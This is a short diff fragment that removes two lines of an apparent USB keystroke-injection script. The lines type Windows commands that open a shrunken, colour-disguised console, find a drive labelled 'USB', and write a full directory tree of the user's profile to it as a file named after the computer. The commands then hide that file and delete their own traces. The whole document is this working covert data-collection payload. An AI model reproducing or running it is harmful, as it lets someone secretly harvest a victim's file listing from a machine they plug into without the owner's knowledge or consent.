@@ -1,2 +1,0 @@
-STRING cmd /k "mode con:cols=18 lines=1&color FE&cd %userprofile%&for /f %d in ('wmic volume get driveletter^, label ^| findstr "USB"') do set myd=%d&echo tree /a /f > echotree.cmd"
-STRING echotree.cmd > %myd%/%computername%.txt&del echotree.cmd&attrib +h %myd%/%computername%.txt&exit
